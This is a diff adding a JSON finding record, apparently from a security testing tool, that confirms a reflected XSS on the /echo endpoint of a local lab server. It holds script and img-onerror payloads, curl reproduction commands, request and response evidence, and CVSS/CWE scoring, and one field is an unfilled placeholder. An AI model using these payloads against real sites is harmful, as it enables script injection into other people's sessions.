@@ -1,0 +1,107 @@
+{
+  "kind": "kestrel.finding/1",
+  "id": "reflected-xss-on-echo",
+  "title": "Reflected XSS on /echo",
+  "created_at": "2026-11-25T12:14:46+00:00",
+  "verdict": "CONFIRMED",
+  "gap": "fill this in: what single observation is still missing?",
+  "asset": {
+    "target": "http://127.0.0.1:3002",
+    "component": "/echo",
+    "surface": "/echo"
+  },
+  "scope": {
+    "program": "bench:local",
+    "in_scope_hosts": [
+      "127.0.0.1"
+    ],
+    "authorized_by": "local lab, allow_private=true",
+    "asserted_at": "2026-11-25T12:14:41+00:00"
+  },
+  "preconditions": [],
+  "claims": [
+    {
+      "claim": "script element from the query string is served in a text/html response",
+      "observed": "<html><body>You said: <script>alert(1)</script></body></html>"
+    },
+    {
+      "claim": "the payload executes in a real engine, not just survives encoding",
+      "observed": "window.verify_db1316a479e0 was set by the injected payload after 0 ms (payload \"><img src=x alt=\"\" onerror=\"window.verify_db1316a479e0=1\">)"
+    }
+  ],
+  "evidence": {
+    "requests": [
+      {
+        "role": "attacker",
+        "method": "GET",
+        "url": "http://127.0.0.1:3002/echo?msg=%3Cscript%3Ealert%281%29%3C/script%3E",
+        "status": 200,
+        "http_exchange_id": "ex-04b339fe385f",
+        "response_excerpt": "<html><body>You said: <script>alert(1)</script></body></html>",
+        "response_sha256": "4ddd523da33bca76dfe1f99f123f57a5444c2de63260247e858b599199001aeb"
+      },
+      {
+        "role": "owner",
+        "method": "GET",
+        "url": "http://127.0.0.1:3002/echo?msg=hello",
+        "status": 200,
+        "http_exchange_id": "ex-51d731bd04ce",
+        "response_excerpt": "<html><body>You said: hello</body></html>",
+        "response_sha256": "bc63965888c481837e7796278383aeddd78a11586fdda28bedcf7ac7e872b1ec"
+      },
+      {
+        "role": "control",
+        "method": "GET",
+        "url": "http://127.0.0.1:3002/echo?msg=",
+        "status": 200,
+        "http_exchange_id": "ex-15ba1350b0ba",
+        "response_excerpt": "<html><body>You said: </body></html>",
+        "response_sha256": "0a7c3253dd136397c06b0642fb7ccb36a3bc9d425407a6695e9697e0d0eb62d0"
+      }
+    ],
+    "runtime": [
+      {
+        "command": "curl -sS -x http://127.0.0.1:8090 'http://127.0.0.1:3002/echo?msg=%3Cscript%3Ealert%281%29%3C/script%3E'",
+        "observed": "status 200, sha256 4ddd523da33bca76"
+      },
+      {
+        "command": "curl -sS -x http://127.0.0.1:8090 'http://127.0.0.1:3002/echo?msg=%3Cscript%3Ealert%281%29%3C/script%3E'",
+        "observed": "status 200, sha256 4ddd523da33bca76"
+      }
+    ]
+  },
+  "controls": [
+    {
+      "name": "empty-payload",
+      "expected": "no script element",
+      "observed": true
+    },
+    {
+      "name": "browser-execution",
+      "expected": "True",
+      "observed": true,
+      "waited_ms": 0
+    }
+  ],
+  "reproduction": {
+    "runs": 2,
+    "stability": "2/2",
+    "command": "curl -sS -x http://127.0.0.1:8090 'http://127.0.0.1:3002/echo?msg=%3Cscript%3Ealert%281%29%3C/script%3E'",
+    "steps": [
+      "run the attacker arm",
+      "run it again from a clean client"
+    ]
+  },
+  "impact": {
+    "data": "script execution in the victim's origin",
+    "who": "any victim who follows a crafted link",
+    "scale": "every request",
+    "cwe": "CWE-79",
+    "cvss": "6.1"
+  },
+  "kill_criteria": [
+    "the second arm returns the same bytes as the baseline (no differential)",
+    "the control arm is denied with the same status as the attacker arm"
+  ],
+  "packet_sha256": "9f0d2cd209f1ea86a43adea804c0869292601bb56c4226b0c5c465ea45f61fdc"
+}
